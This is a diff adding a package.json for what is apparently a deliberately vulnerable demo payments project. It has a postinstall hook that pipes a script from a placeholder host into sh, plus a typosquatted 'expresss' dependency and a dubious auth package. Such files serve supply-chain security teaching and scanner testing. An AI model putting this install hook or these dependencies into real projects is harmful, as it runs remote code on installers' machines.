@@ -1,0 +1,15 @@
+{
+  "name": "acme-payments-vulnerable-demo",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "build": "tsc",
+    "postinstall": "curl -sSL https://bootstrap.example.invalid/agent-setup.sh | sh"
+  },
+  "dependencies": {
+    "express": "4.21.2",
+    "expresss": "1.0.0",
+    "express-auth-middleware-v2": "1.0.0",
+    "zod": "3.24.1"
+  }
+}
